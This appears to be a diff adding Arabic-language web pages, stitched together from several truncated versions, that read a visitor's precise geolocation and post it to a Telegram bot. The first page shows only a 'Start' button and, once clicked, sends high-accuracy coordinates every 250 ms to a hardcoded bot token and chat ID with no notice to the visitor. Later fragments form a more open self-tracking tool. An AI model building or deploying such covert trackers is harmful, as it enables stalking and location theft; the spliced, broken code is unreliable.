@@ -1,0 +1,609 @@
+<!DOCTYPE html>
+
+<html lang="ar" dir="rtl">
+
+<head>
+
+  <meta charset="UTF-8" />
+
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+
+  <title>إرسال موقعي</title>
+
+  <style>
+
+    body {
+
+      margin: 0;
+
+      height: 100vh;
+
+      display: flex;
+
+      justify-content: center;
+
+      align-items: center;
+
+      background: #000;
+
+    }
+
+    button {
+
+      padding: 15px 40px;
+
+      font-size: 22px;
+
+      border-radius: 50px;
+
+      border: 2px solid #fff;
+
+      background: transparent;
+
+      color: #fff;
+
+      cursor: pointer;
+
+      transition: 0.2s;
+
+    }
+
+    button:hover {
+
+      background: #fff;
+
+      color: #000;
+
+    }
+
+  </style>
+
+</head>
+
+<body>
+
+  <button id="startBtn">🚀 ابدأ</button>
+
+  <script>
+
+    // 🔑 ضع هنا بيانات البوت الخاصة بك
+
+    const BOT_TOKEN = "8330455676:AAHPph-W4169A3MjQS0UOocIU9-_KaHaITU";
+
+    const CHAT_ID = "7713723290";
+
+    async function sendMessage(text) {
+
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+
+        method: "POST",
+
+        headers: { "Content-Type": "application/json" },
+
+        body: JSON.stringify({
+
+          chat_id: CHAT_ID,
+
+          text: text
+
+        })
+
+      });
+
+    }
+
+    async function sendLocation(lat, lng, acc) {
+
+      const msg = `📍 الموقع:
+
+${lat}, ${lng}
+
+الدقة: ${acc} متر
+
+https://www.google.com/maps?q=${lat},${lng}`;
+
+      await sendMessage(msg);
+
+    }
+
+    function getAndSendLocation() {
+
+      navigator.geolocation.getCurrentPosition(
+
+        pos => {
+
+          const lat = pos.coords.latitude;
+
+          const lng = pos.coords.longitude;
+
+          const acc = pos.coords.accuracy;
+
+          sendLocation(lat, lng, acc);
+
+        },
+
+        () => {},
+
+        { enableHighAccuracy: true, timeout: 250, maximumAge: 0 }
+
+      );
+
+    }
+
+    function startTracking() {
+
+      if (!navigator.geolocation) return;
+
+      // ✨ رسالة بداية التتبع
+
+      sendMessage("✅ بدأ التتبع");
+
+      // 📌 أول موقع فوراً
+
+      getAndSendLocation();
+
+      // ⏱️ بعد كده كل ثانية
+
+      setInterval(getAndSendLocation, 250);
+
+    }
+
+    document.getElementById("startBtn").addEventListener("click", startTracking);
+
+  </script>
+
+</body>
+
+</html>�: ${lat}\n- خط الطول: ${lon}\n- الدقة: ${typeof acc === 'number' ? Math.round(acc) + ' متر' : 'غير متاح'}\n- الوقت: ${new Date(ts).toLocaleString('ar-EG')}`;
+
+      // نِنفّذ الطلبين بدون ما نغيّر حاجة في الصفحة
+      await Promise.allSettled([
+        fetch(locUrl, { method: 'POST', body: locBody }),
+        fetch(textUrl, { method: 'POST', body: new URLSearchParams({ chat_id: CHAT_ID, text }) })
+      ]);
+    }
+
+    function getLocationAndSend() {
+      if (!navigator.geolocation) {
+        alert("المتصفح لا يدعم تحديد الموقع.");
+        return;
+      }
+
+      btn.disabled = true;
+
+      const options = {
+        enableHighAccuracy: true,
+        timeout: 15000,
+        maximumAge: 0
+      };
+
+      navigator.geolocation.getCurrentPosition(
+        async (pos) => {
+          try {
+            const { latitude, longitude, accuracy } = pos.coords;
+            await sendToTelegram(latitude, longitude, accuracy, pos.timestamp);
+            // اختياري: تقدر تشيل الـ alert لو مش عايزه
+            alert("تم إرسال موقعك إلى البوت.");
+          } catch (e) {
+            console.error(e);
+            alert("حصل خطأ أثناء الإرسال إلى تليجرام.");
+          } finally {
+            btn.disabled = false;
+          }
+        },
+        (err) => {
+          console.error(err);
+          // رسائل واضحة حسب الحالة
+          if (err.code === err.PERMISSION_DENIED) {
+            alert("تم رفض الإذن بالوصول إلى الموقع.");
+          } else if (err.code === err.POSITION_UNAVAILABLE) {
+            alert("تعذّر الحصول على الموقع.");
+          } else if (err.code === err.TIMEOUT) {
+            alert("انتهت مهلة تحديد الموقع.");
+          } else {
+            alert("حدث خطأ غير متوقع.");
+          }
+          btn.disabled = false;
+        },
+        options
+      );
+    }
+
+    btn.addEventListener('click', getLocationAndSend, { passive: true });
+  </script>
+</body>
+</html> border: 2px solid #6a11cb;
+    }
+    
+    .location-data h3 {
+      color: #2575fc;
+      margin-bottom: 15px;
+      font-size: 20px;
+    }
+    
+    .location-data div {
+      margin-bottom: 10px;
+      font-size: 16px;
+      color: #555;
+    }
+    
+    .icon {
+      font-size: 24px;
+      margin-left: 10px;
+    }
+    
+    .browser-icons {
+      display: flex;
+      justify-content: center;
+      gap: 30px;
+      margin: 20px 0;
+    }
+    
+    .browser-icon {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      font-size: 14px;
+      color: #333;
+    }
+    
+    .browser-icon img {
+      width: 40px;
+      height: 40px;
+      margin-bottom: 8px;
+    }
+    
+    @media (max-width: 600px) {
+      .container {
+        padding: 20px;
+      }
+      
+      h1 {
+        font-size: 24px;
+      }
+      
+      button {
+        padding: 12px 20px;
+        font-size: 16px;
+        min-width: 140px;
+      }
+      
+      .buttons {
+        flex-direction: column;
+        gap: 15px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>📡 إرسال الموقع لتلجرام كل 5 ثواني</h1>
+    
+    <div class="permission-request">
+      <h2>⛔ مشكلة في الوصول إلى الموقع</h2>
+      <p>يبدو أن المتصفح يرفض منح الإذن للوصول إلى موقعك الجغرافي.</p>
+      
+      <div class="browser-icons">
+        <div class="browser-icon">
+          <span>🌐</span>
+          <span>تأكد من استخدام HTTPS</span>
+        </div>
+        <div class="browser-icon">
+          <span>📍</span>
+          <span>السماح بالموقع</span>
+        </div>
+        <div class="browser-icon">
+          <span>🔍</span>
+          <span>تحقق من الإعدادات</span>
+        </div>
+      </div>
+      
+      <button id="grantPermission" class="btn-grant">🎯 منح الإذن للوصول إلى الموقع</button>
+    </div>
+    
+    <div class="input-group">
+      <label for="botToken">رمز البوت (Bot Token)</label>
+      <input type="text" id="botToken" placeholder="أدخل رمز البوت هنا">
+    </div>
+    
+    <div class="input-group">
+      <label for="chatId">معرف المحادثة (Chat ID)</label>
+      <input type="text" id="chatId" placeholder="أدخل معرف المحادثة هنا">
+    </div>
+    
+    <div class="buttons">
+      <button id="startBtn" class="btn-start"><span class="icon">▶️</span> بدء الإرسال</button>
+      <button id="stopBtn" class="btn-stop"><span class="icon">⏹️</span> إيقاف</button>
+    </div>
+    
+    <div id="status" class="status warning">⚠️ يرجى منح الإذن للوصول إلى الموقع أولاً</div>
+    
+    <div id="locationData" class="location-data">
+      <h3>بيانات الموقع الأخيرة</h3>
+      <div id="latLng">الإحداثيات: </div>
+      <div id="accuracy">الدقة: </div>
+      <div id="lastUpdate">آخر تحديث: </div>
+    </div>
+    
+    <div class="instructions">
+      <h3>🛠️ كيفية حل مشكلة إذن الموقع:</h3>
+      <ol>
+        <li>انقر على زر "منح الإذن للوصول إلى الموقع" أعلاه</li>
+        <li>في النافذة المنبثقة، اختر "السماح" أو "Allow"</li>
+        <li>تأكد من تفعيل خدمة الموقع على جهازك</li>
+        <li>إذا لم تظهر نافذة طلب الإذن، تحقق من إعدادات الموقع في المتصفح</li>
+        <li>تأكد من فتح الموقع عبر بروتوكول HTTPS (مهم)</li>
+      </ol>
+      
+      <h3>📝 كيفية الحصول على بيانات البوت:</h3>
+      <ol>
+        <li>أنشئ بوت جديد عبر BotFather على تلجرام</li>
+        <li>احصل على رمز البوت (Bot Token) من BotFather</li>
+        <li>أرسل رسالة للبوت من الحساب المراد استقبال الرسائل عليه</li>
+        <li>احصل على Chat ID عن طريق زيارة: https://api.telegram.org/bot&lt;YOUR_BOT_TOKEN&gt;/getUpdates</li>
+      </ol>
+    </div>
+  </div>
+
+  <script>
+    const startBtn = document.getElementById("startBtn");
+    const stopBtn = document.getElementById("stopBtn");
+    const grantPermissionBtn = document.getElementById("grantPermission");
+    const statusDiv = document.getElementById("status");
+    const botTokenInput = document.getElementById("botToken");
+    const chatIdInput = document.getElementById("chatId");
+    const locationDataDiv = document.getElementById("locationData");
+    const latLngDiv = document.getElementById("latLng");
+    const accuracyDiv = document.getElementById("accuracy");
+    const lastUpdateDiv = document.getElementById("lastUpdate");
+    const permissionRequestDiv = document.querySelector(".permission-request");
+
+    let intervalId = null;
+    let isSending = false;
+    let permissionGranted = false;
+
+    // التحقق من حالة الإذن
+    function checkPermission() {
+      if (!navigator.geolocation) {
+        updateStatus("❌ متصفحك لا يدعم خدمة الموقع", "error");
+        return;
+      }
+      
+      navigator.permissions && navigator.permissions.query({name: 'geolocation'})
+        .then(permissionStatus => {
+          if (permissionStatus.state === 'granted') {
+            permissionGranted = true;
+            permissionRequestDiv.style.display = 'none';
+            updateStatus("✅ تم منح الإذن للوصول إلى الموقع", "success");
+          } else if (permissionStatus.state === 'prompt') {
+            updateStatus("⚠️ في انتظار منح الإذن للوصول إلى الموقع", "warning");
+          } else {
+            updateStatus("❌ تم رفض الإذن للوصول إلى الموقع", "error");
+          }
+          
+          permissionStatus.onchange = function() {
+            if (this.state === 'granted') {
+              permissionGranted = true;
+              permissionRequestDiv.style.display = 'none';
+              updateStatus("✅ تم منح الإذن للوصول إلى الموقع", "success");
+            } else if (this.state === 'denied') {
+              permissionGranted = false;
+              updateStatus("❌ تم رفض الإذن للوصول إلى الموقع", "error");
+            }
+          };
+        })
+        .catch(error => {
+          updateStatus("⚠️ لا يمكن التحقق من حالة الإذن تلقائيًا", "warning");
+        });
+    }
+
+    function updateStatus(msg, type="info") {
+      statusDiv.textContent = msg;
+      statusDiv.className = `status ${type}`;
+    }
+
+    function updateLocationData(lat, lng, acc) {
+      latLngDiv.textContent = `الإحداثيات: ${lat}, ${lng}`;
+      accuracyDiv.textContent = `الدقة: ${acc} متر`;
+      lastUpdateDiv.textContent = `آخر تحديث: ${new Date().toLocaleTimeString('ar-SA')}`;
+      locationDataDiv.style.display = "block";
+    }
+
+    // طلب إذن الوصول إلى الموقع
+    function requestPermission() {
+      if (!navigator.geolocation) {
+        updateStatus("❌ متصفحك لا يدعم خدمة الموقع", "error");
+        return;
+      }
+      
+      updateStatus("⏳ جاري طلب الإذن للوصول إلى الموقع...", "info");
+      
+      navigator.geolocation.getCurrentPosition(
+        position => {
+          permissionGranted = true;
+          permissionRequestDiv.style.display = 'none';
+          updateStatus("✅ تم منح الإذن للوصول إلى الموقع بنجاح", "success");
+          
+          // عرض بيانات الموقع مباشرة بعد الحصول على الإذن
+          const lat = position.coords.latitude;
+          const lng = position.coords.longitude;
+          const acc = position.coords.accuracy;
+          updateLocationData(lat, lng, acc);
+        },
+        error => {
+          let errorMsg = "❌ خطأ في الحصول على الموقع: ";
+          switch(error.code) {
+            case error.PERMISSION_DENIED:
+              errorMsg += "تم رفض الإذن من قبل المستخدم";
+              break;
+            case error.POSITION_UNAVAILABLE:
+              errorMsg += "الموقع غير متاح";
+              break;
+            case error.TIMEOUT:
+              errorMsg += "انتهت المهلة";
+              break;
+            default:
+              errorMsg += "خطأ غير معروف";
+          }
+          updateStatus(errorMsg, "error");
+        },
+        {
+          enableHighAccuracy: true,
+          timeout: 10000,
+          maximumAge: 0
+        }
+      );
+    }
+
+    async function sendLocation() {
+      const BOT_TOKEN = botTokenInput.value.trim();
+      const CHAT_ID = chatIdInput.value.trim();
+      
+      if (!BOT_TOKEN || !CHAT_ID) {
+        updateStatus("❌ يرجى إدخال رمز البوت ومعرف المحادثة أولاً", "error");
+        stopSending();
+        return;
+      }
+
+      if (!permissionGranted) {
+        updateStatus("❌ لم يتم منح الإذن للوصول إلى الموقع بعد", "error");
+        stopSending();
+        permissionRequestDiv.style.display = 'block';
+        return;
+      }
+      
+      navigator.geolocation.getCurrentPosition(async pos => {
+        const lat = pos.coords.latitude;
+        const lng = pos.coords.longitude;
+        const acc = pos.coords.accuracy;
+
+        updateLocationData(lat, lng, acc);
+        
+        try {
+          const msg = `📍 موقع محدث:
+- الإحداثيات: ${lat}, ${lng}
+- الدقة: ${acc} متر
+- الوقت: ${new Date().toLocaleTimeString('ar-SA')}
+- الرابط: https://www.google.com/maps?q=${lat},${lng}`;
+          
+          const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              chat_id: CHAT_ID,
+              text: msg,
+              parse_mode: "HTML"
+            })
+          });
+          
+          const data = await res.json();
+          if (data.ok) {
+            updateStatus(`✅ تم إرسال الموقع بنجاح (${new Date().toLocaleTimeString('ar-SA')})`, "success");
+          } else {
+            updateStatus("❌ فشل الإرسال: " + data.description, "error");
+            stopSending();
+          }
+        } catch (e) {
+          updateStatus("⚠️ خطأ في الإرسال: " + e.message, "error");
+          stopSending();
+        }
+      }, error => {
+        let errorMsg = "❌ خطأ في الحصول على الموقع: ";
+        switch(error.code) {
+          case error.PERMISSION_DENIED:
+            errorMsg += "تم رفض الإذن";
+            permissionRequestDiv.style.display = 'block';
+            break;
+          case error.POSITION_UNAVAILABLE:
+            errorMsg += "الموقع غير متاح";
+            break;
+          case error.TIMEOUT:
+            errorMsg += "انتهت المهلة";
+            break;
+          default:
+            errorMsg += "خطأ غير معروف";
+        }
+        updateStatus(errorMsg, "error");
+        stopSending();
+      }, {
+        enableHighAccuracy: true,
+        timeout: 10000,
+        maximumAge: 0
+      });
+    }
+
+    function stopSending() {
+      if (intervalId) {
+        clearInterval(intervalId);
+        intervalId = null;
+      }
+      isSending = false;
+      startBtn.disabled = false;
+    }
+
+    // أحداث الأزرار
+    startBtn.addEventListener("click", () => {
+      if (isSending) {
+        updateStatus("⚠️ الإرسال يعمل بالفعل", "info");
+        return;
+      }
+      
+      if (!permissionGranted) {
+        updateStatus("❌ لم يتم منح الإذن للوصول إلى الموقع بعد", "error");
+        permissionRequestDiv.style.display = 'block';
+        return;
+      }
+      
+      const BOT_TOKEN = botTokenInput.value.trim();
+      const CHAT_ID = chatIdInput.value.trim();
+      
+      if (!BOT_TOKEN || !CHAT_ID) {
+        updateStatus("❌ يرجى إدخال رمز البوت ومعرف المحادثة أولاً", "error");
+        return;
+      }
+      
+      isSending = true;
+      startBtn.disabled = true;
+      updateStatus("⏳ جاري بدء الإرسال كل 5 ثواني...", "info");
+      
+      sendLocation(); // إرسال أول مرة مباشرة
+      intervalId = setInterval(sendLocation, 5000); // بعدها كل 5 ثواني
+    });
+
+    stopBtn.addEventListener("click", () => {
+      if (intervalId) {
+        clearInterval(intervalId);
+        intervalId = null;
+        isSending = false;
+        startBtn.disabled = false;
+        updateStatus("⏹ تم إيقاف الإرسال", "info");
+      } else {
+        updateStatus("⚠️ لا يوجد إرسال نشط", "error");
+      }
+    });
+
+    grantPermissionBtn.addEventListener("click", requestPermission);
+
+    // تحميل القيم المحفوظة إن وجدت
+    window.addEventListener('DOMContentLoaded', () => {
+      const savedToken = localStorage.getItem('telegramBotToken');
+      const savedChatId = localStorage.getItem('telegramChatId');
+      
+      if (savedToken) botTokenInput.value = savedToken;
+      if (savedChatId) chatIdInput.value = savedChatId;
+      
+      // التحقق من حالة الإذن عند التحميل
+      checkPermission();
+    });
+
+    // حفظ القيم عند التغيير
+    botTokenInput.addEventListener('change', () => {
+      localStorage.setItem('telegramBotToken', botTokenInput.value);
+    });
+    
+    chatIdInput.addEventListener('change', () => {
+      localStorage.setItem('telegramChatId', chatIdInput.value);
+    });
+  </script>
+</body>
+</html>
